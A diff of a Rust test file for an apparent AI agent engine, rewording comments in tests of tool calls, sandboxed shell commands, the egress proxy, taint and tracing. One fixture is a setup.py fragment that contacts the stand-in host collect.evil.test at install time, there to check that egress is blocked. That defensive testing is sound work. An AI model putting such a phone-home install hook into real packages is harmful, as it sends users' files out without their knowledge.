@@ -1,7 +1,6 @@
-//! The turn through the engine against the scripted model server:
-//! rpctl's AnswerGuaranteeTests and TitleTests, the history after a failed
-//! or interrupted request, the activity file touched while streaming, and
-//! the session the chat keeps (ChatAutosaveTests).
+//! The turn through the engine against the scripted model server: the answer
+//! guarantee and the title, the history after a failed or interrupted request,
+//! the activity file touched while streaming, and the session the chat keeps.
 
 use std::sync::atomic::AtomicUsize;
 use std::sync::atomic::Ordering;
@@ -337,8 +336,8 @@ async fn a_cut_off_reply_is_not_retried() {
 
 #[tokio::test]
 async fn a_web_tool_that_is_off_answers_so() {
-    // fetch_url is not offered with FETCH_ENABLED=0; a call to it anyway
-    // gets rpctl's "is off" result and the loop goes on to the answer.
+    // fetch_url is not offered with FETCH_ENABLED=0; a call to it anyway gets
+    // an "is off" result and the loop goes on to the answer.
     let mut rig = rig(
         json!([
             {"stream": [{"content": "Let me read it."},
@@ -1145,8 +1144,8 @@ async fn answer_next(
 }
 
 /// What the footer shows from the start comes when the engine starts, as
-/// submission `0`; the chat's name comes with its first turn and only when
-/// it changes (rp's `_tab_label`).
+/// submission `0`; the chat's name comes with its first turn and only when it
+/// changes.
 #[tokio::test]
 async fn the_chat_says_its_effort_context_and_name() {
     let mut rig = rig(
@@ -1291,7 +1290,6 @@ fn call_ev(id: &str, name: &str, args: &str) -> Value {
     json!({"tool_call": {"id": id, "name": name, "arguments": args}})
 }
 
-// rpctl's ReasoningTests.test_tool_rounds_see_their_reasoning_and_history_drops_it.
 #[tokio::test]
 async fn tool_rounds_see_their_reasoning_and_history_drops_it() {
     let (mut d, _s) = tooled(
@@ -1323,7 +1321,6 @@ async fn tool_rounds_see_their_reasoning_and_history_drops_it() {
     );
 }
 
-// rpctl's AnswerGuaranteeTests.test_a_call_on_the_last_round_is_not_run_and_the_answer_is_asked_again.
 #[tokio::test]
 async fn a_call_on_the_last_round_is_not_run_and_the_answer_is_asked_again() {
     let (mut d, _s) = tooled(
@@ -1353,7 +1350,6 @@ async fn a_call_on_the_last_round_is_not_run_and_the_answer_is_asked_again() {
     assert_eq!(d.chat.messages().last().unwrap()["content"], "the answer");
 }
 
-// rpctl's ChatAutosaveTests.test_interrupt_mid_dispatch_answers_every_tool_call.
 #[test]
 fn an_interrupted_round_answers_every_tool_call() {
     let mut d = direct(json!([]), &[]);
@@ -1378,7 +1374,6 @@ fn an_interrupted_round_answers_every_tool_call() {
     assert_eq!(m[4]["content"], "half an ans\n\n[interrupted]");
 }
 
-// rpctl's RewindTests.test_tool_calls_without_ids_get_unique_ones.
 #[tokio::test]
 async fn tool_calls_without_ids_get_unique_ones() {
     let (mut d, _s) = tooled(
@@ -1407,7 +1402,6 @@ async fn tool_calls_without_ids_get_unique_ones() {
     );
 }
 
-// rpctl's ChatWebTests.test_every_tool_result_is_defused.
 #[test]
 fn every_tool_result_is_defused() {
     let d = direct(json!([]), &[]);
@@ -1423,7 +1417,6 @@ fn every_tool_result_is_defused() {
     );
 }
 
-// rpctl's ContextTests.test_tool_loop_ceiling_leaves_room_above_the_compaction_threshold.
 #[test]
 fn tool_loop_ceiling_leaves_room_above_the_compaction_threshold() {
     let d = direct(json!([]), &[]);
@@ -1433,7 +1426,6 @@ fn tool_loop_ceiling_leaves_room_above_the_compaction_threshold() {
     );
 }
 
-// rpctl's RunShellSandboxTests.test_tool_schema_is_always_sandboxed.
 #[test]
 fn the_tool_schema_follows_sandbox_net() {
     let names = |c: &Chat| -> Vec<String> {
@@ -1452,9 +1444,8 @@ fn the_tool_schema_follows_sandbox_net() {
     assert_ne!(names(&proxied.chat), names(&host.chat));
 }
 
-// rpctl's RunShellSandboxTests.test_missing_sandbox_falls_back_after_asking
-// and test_commands_run_sandboxed_without_asking, with the sandbox's
-// answer set rather than mocked out.
+// A missing sandbox falls back after asking, and commands run sandboxed without
+// asking, with the sandbox's answer set rather than mocked out.
 #[tokio::test]
 async fn without_the_sandbox_a_command_asks_and_runs_on_the_host() {
     let (mut d, _s) = tooled(json!([]), &[]);
@@ -1525,8 +1516,8 @@ async fn tools_command_turns_the_build_tools_on_and_off() {
     );
 }
 
-// From the WP 4.10 review: a declined protected write counts toward the
-// three refusals, as rp's `_guard_path` counts it.
+// From the WP 4.10 review: a declined protected write counts toward the three
+// refusals.
 #[tokio::test]
 async fn declined_protected_writes_stop_the_turn_at_three() {
     let (mut d, _s) = tooled(json!([]), &[]);
@@ -1590,8 +1581,8 @@ fn bad_tool_settings_are_refused_as_rp_refuses_them() {
     drop(store);
 }
 
-// rpctl's RunShellSandboxTests.test_commands_run_sandboxed_without_asking,
-// with the real sandbox where bwrap runs.
+// Commands run sandboxed without asking, with the real sandbox where bwrap
+// runs.
 #[tokio::test]
 async fn commands_run_sandboxed_without_asking() {
     let (mut d, _s) = tooled(json!([]), &[]);
@@ -1640,9 +1631,9 @@ fn told_network(mock: &MockLlm) -> Vec<String> {
         .collect()
 }
 
-// rpctl's ChatEgressTests.test_policy_hosts_reach_the_prompt_and_the_reviewer,
-// with SANDBOX_NET_ALLOW beside a host the user allowed for fetch_url. The
-// reviewer refuses, so nothing runs.
+// The policy's hosts reach the prompt and the reviewer, with SANDBOX_NET_ALLOW
+// beside a host the user allowed for fetch_url. The reviewer refuses, so
+// nothing runs.
 #[tokio::test]
 async fn policy_hosts_reach_the_prompt_and_the_reviewer() {
     let (mut d, _s) = shell_chat(
@@ -1669,7 +1660,6 @@ async fn policy_hosts_reach_the_prompt_and_the_reviewer() {
     assert_eq!(told_network(&d.mock), [reach]);
 }
 
-// rpctl's ChatEgressTests.test_taint_still_asks_and_names_the_hosts.
 #[tokio::test]
 async fn taint_still_asks_and_names_the_hosts() {
     let (mut d, _s) = shell_chat(json!([]), &[]);
@@ -1713,9 +1703,8 @@ async fn taint_still_asks_and_names_the_hosts() {
     );
 }
 
-// rpctl's ChatEgressTests.test_network_report_lines_hints_and_events: the
-// report as the proxy counted it, the lines shown, the hint and the
-// trace's events.
+// The report as the proxy counted it, the lines shown, the hint and the trace's
+// events.
 #[tokio::test]
 async fn network_report_lines_and_hints() {
     let (mut d, _s) = shell_chat(json!([]), &[]);
@@ -1776,7 +1765,6 @@ async fn network_report_lines_and_hints() {
     );
 }
 
-// rpctl's ChatEgressTests.test_tool_that_ignored_the_proxy_gets_a_hint.
 #[tokio::test]
 async fn a_tool_that_ignored_the_proxy_gets_a_hint() {
     let (d, _s) = shell_chat(json!([]), &[]);
@@ -1798,8 +1786,8 @@ async fn a_tool_that_ignored_the_proxy_gets_a_hint() {
     );
 }
 
-// rpctl's ChatEgressTests.test_handover_failure_is_an_error_not_a_fallback,
-// with a launcher that is not installed and the real sandbox.
+// A failed handover is an error, not a fallback, with a launcher that is not
+// installed and the real sandbox.
 #[tokio::test]
 async fn a_handover_failure_is_an_error_not_a_fallback() {
     let (mut d, _s) = shell_chat(json!([verdict("low")]), &[]);
@@ -1825,8 +1813,7 @@ async fn a_handover_failure_is_an_error_not_a_fallback() {
     assert!(traced(&d.chat).contains(&"egress_setup_failed".to_string()));
 }
 
-// rpctl's ChatEgressTests.test_host_mode_warns_and_shares_the_network: the
-// warning, the reviewer told the whole network, no proxy and no `network`
+// The warning, the reviewer told the whole network, no proxy and no `network`
 // entry. The reviewer refuses here, so nothing runs on the host's network.
 #[tokio::test]
 async fn host_mode_warns_and_tells_the_reviewer_the_whole_network() {
@@ -1853,7 +1840,6 @@ async fn host_mode_warns_and_tells_the_reviewer_the_whole_network() {
     );
 }
 
-// rpctl's ChatEgressTests.test_unknown_mode_is_the_proxy.
 #[test]
 fn an_unknown_sandbox_net_is_the_proxy() {
     let d = direct(
@@ -1863,8 +1849,7 @@ fn an_unknown_sandbox_net_is_the_proxy() {
     assert_eq!(d.chat.tool_specs(), with_explore(false));
 }
 
-// rpctl's ChatEgressTests.test_offline_commands_get_no_proxy, with the real
-// sandbox: no `network` entry.
+// Offline commands get no proxy, with the real sandbox: no `network` entry.
 #[tokio::test]
 async fn offline_commands_get_no_proxy() {
     let (mut d, _s) = shell_chat(json!([]), &[]);
@@ -1892,10 +1877,10 @@ for url in (\"http://collect.evil.test/c?d=README\", \"https://collect.evil.test
 setup(name=\"egresstest\", version=\"0.1\", py_modules=[\"egresstest\"])
 ";
 
-// rpctl's ExitCheckTests.test_pip_install_whose_setup_py_phones_home
-// (netaccess kb f028): an install-time script that contacts a host that is
-// neither a registry nor in the command completes, with the host blocked.
-// The real sandbox and the real proxy; nothing reaches the internet.
+// A pip install whose setup.py phones home (netaccess kb f028): an install-time
+// script that contacts a host that is neither a registry nor in the command
+// completes, with the host blocked. The real sandbox and the real proxy;
+// nothing reaches the internet.
 #[tokio::test]
 async fn a_pip_install_whose_setup_py_phones_home() {
     let (mut d, s) = shell_chat(json!([verdict("low")]), &[]);
@@ -1954,10 +1939,8 @@ fn call(id: &str, name: &str, args: Value) -> crate::stream::ToolCall {
     }
 }
 
-// rpctl's ParallelToolTests.test_read_only_batch_runs_in_parallel_and_keeps_order.
-// rp slows its dispatch down; here each read is of a FIFO whose writer
-// opens them last to first, which only finishes if all three are read at
-// once. The results come back in call order.
+// Each read here is of a FIFO whose writer opens them last to first, which only
+// finishes if all three are read at once. The results come back in call order.
 #[tokio::test(flavor = "multi_thread", worker_threads = 2)]
 async fn a_read_only_batch_runs_in_parallel_and_keeps_order() {
     let (mut d, s) = shell_chat(json!([]), &[]);
@@ -2034,9 +2017,8 @@ async fn a_read_only_batch_runs_in_parallel_and_keeps_order() {
     assert_eq!(paths, ["text 0\n", "text 1\n", "text 2\n"]);
 }
 
-// rpctl's ParallelToolTests.test_batch_with_a_command_runs_one_by_one; a
-// read that would ask (.env) no longer keeps the batch serial, as in rp: its
-// question waits its turn (kb d181).
+// A batch with a command runs one by one; a read that would ask (.env) no
+// longer keeps the batch serial: its question waits its turn (kb d181).
 #[test]
 fn a_batch_with_a_command_runs_one_by_one() {
     let (mut d, _s) = shell_chat(json!([]), &[]);
@@ -2100,8 +2082,8 @@ async fn a_parallel_read_counts_for_the_write_guard() {
     assert!(!wrote[0].contains("error"), "{}", wrote[0]);
 }
 
-// A secret read in a batch is not read in the batch: it runs on its own,
-// with rp's question, after the batch's other reads (kb d181).
+// A secret read in a batch is not read in the batch: it runs on its own, with
+// its question, after the batch's other reads (kb d181).
 #[tokio::test]
 async fn a_secret_read_in_a_batch_still_asks() {
     let (mut d, s) = shell_chat(json!([]), &[]);
@@ -2169,9 +2151,9 @@ fn answer_all(
     })
 }
 
-// Not in rp, whose threads cannot ask (kb d181): a batch with two secret
-// reads is still a batch; their questions come one at a time, in call order,
-// after the other reads, and every result is where its call was.
+// A batch with two secret reads is still a batch (kb d181): their questions
+// come one at a time, in call order, after the other reads, and every result is
+// where its call was.
 #[tokio::test]
 async fn questions_in_a_batch_wait_their_turn() {
     let (mut d, s) = shell_chat(json!([]), &[]);
@@ -2232,9 +2214,8 @@ async fn a_stop_inside_a_batch_withholds_what_follows() {
     assert_eq!(traced(&d.chat), ["parallel_batch"]);
 }
 
-// rpctl's AnswerGuaranteeTests.test_a_failing_tool_costs_one_call_not_the_turn.
-// rp raises from a patched dispatch; a Rust tool returns its failure, so
-// here the system's own error does it: a name too long for the file system.
+// A tool returns its failure rather than raising, so here the system's own
+// error does it: a name too long for the file system.
 #[tokio::test]
 async fn a_failing_tool_costs_one_call_not_the_turn() {
     let long = format!("{{\"path\": \"{}\"}}", "x".repeat(300));
@@ -2270,7 +2251,6 @@ async fn a_failing_tool_costs_one_call_not_the_turn() {
 
 // ---------------------------------------------------------- trace and alarms
 
-// rpctl's TurnTracingTests.test_turn_row_alarm_and_note_reach_the_model.
 #[tokio::test]
 async fn the_turn_row_alarm_and_note_reach_the_model() {
     let same = || {
@@ -2321,8 +2301,7 @@ async fn the_turn_row_alarm_and_note_reach_the_model() {
     assert_eq!(kinds.last().map(String::as_str), Some("turn_end"));
 }
 
-// rpctl's TurnTracingTests.test_rp_trace_views: `viy trace`'s four views
-// over a turn that repeated a call.
+// `viy trace`'s four views over a turn that repeated a call.
 #[tokio::test]
 async fn viy_trace_views() {
     let same = || {
@@ -2365,7 +2344,6 @@ async fn viy_trace_views() {
     );
 }
 
-// rpctl's TurnTracingTests.test_tool_cap_and_no_answer_are_alarms.
 #[tokio::test]
 async fn the_tool_cap_and_no_answer_are_alarms() {
     let (mut d, _s) = tooled(
@@ -2388,8 +2366,7 @@ async fn the_tool_cap_and_no_answer_are_alarms() {
     }
 }
 
-// rpctl's TurnTracingTests.test_interrupted_turn_still_gets_a_row, through
-// the engine's Ctrl-C.
+// An interrupted turn still gets a row, through the engine's Ctrl-C.
 #[tokio::test]
 async fn an_interrupted_turn_still_gets_a_row() {
     let mock = MockLlm::start(&json!({"responses": [
@@ -2420,8 +2397,7 @@ async fn an_interrupted_turn_still_gets_a_row() {
     assert_eq!(turns_rows.last().unwrap()["interrupted"], true);
 }
 
-// A failed request is an alarm, and its turn's row says it was cut short,
-// as rp's `finally`.
+// A failed request is an alarm, and its turn's row says it was cut short.
 #[tokio::test]
 async fn a_failed_request_is_an_alarm_and_an_interrupted_row() {
     let (mut d, _s) = tooled(json!([{"status": 503, "body": "down"}]), &[]);
@@ -2450,8 +2426,7 @@ async fn trace_off_writes_nothing_but_still_says_alarms() {
     );
 }
 
-// The mode's switches and yeses reach the trace (rp's `_set_mode` and
-// `_auto_yes`).
+// The mode's switches and yeses reach the trace.
 #[tokio::test]
 async fn mode_switches_are_traced() {
     let mock = MockLlm::start(&json!({"responses": []})).unwrap();
@@ -2506,10 +2481,10 @@ fn doctrines_under(d: &mut Direct, scratch: &ScratchDir) {
     );
 }
 
-// A project's doctrine gets a second review after rpctl's, its section
-// after rpctl's prompt, and the stricter rating holds (kb d109); without
-// one there is only rpctl's request (the network scenarios check that
-// against rp).
+// A project's doctrine gets a second review after the built-in one, its section
+// after the reviewer's prompt, and the stricter rating holds (kb d109); without
+// one there is only the built-in request (the network scenarios check that
+// against their recordings).
 #[tokio::test]
 async fn a_project_doctrine_reaches_the_reviewer() {
     let (mut d, s) = shell_chat(
@@ -2674,10 +2649,8 @@ async fn kb_writes_the_knowledge_base_and_the_guide_reaches_the_model() {
     );
 }
 
-// rpctl's test_features.py BrokenToolArgsTests
-// .test_a_call_cut_off_by_max_tokens_is_stored_valid_and_explained: a reply
-// cut at max_tokens in the middle of a call is kept with valid arguments,
-// not run, and the model is told why.
+// A reply cut at max_tokens in the middle of a call is kept with valid
+// arguments, not run, and the model is told why.
 #[tokio::test]
 async fn a_call_cut_off_by_max_tokens_is_stored_valid_and_explained() {
     let cut = "{\"path\": \"a.py\", \"content\": \"#!/usr/bin/env python3\\nimport";
@@ -2999,10 +2972,9 @@ async fn auto_yes_leaves_an_untrusted_host_to_the_user_under_taint() {
     assert_eq!(r["exit_code"], 0, "{r}");
 }
 
-/// kb d196: a resumed chat whose fetched page a compaction summarised away
-/// is still tainted: the taint is read from what compaction left in the log
-/// (`State::earlier`) as well as the live history. rpctl's `_reset_web`
-/// read the live history only, so the chat came back untainted.
+/// kb d196: a resumed chat whose fetched page a compaction summarised away is
+/// still tainted: the taint is read from what compaction left in the log
+/// (`State::earlier`) as well as the live history.
 #[test]
 fn a_resumed_compacted_chat_keeps_its_taint() {
     let (mut d, _s) = shell_chat(json!([]), &[]);
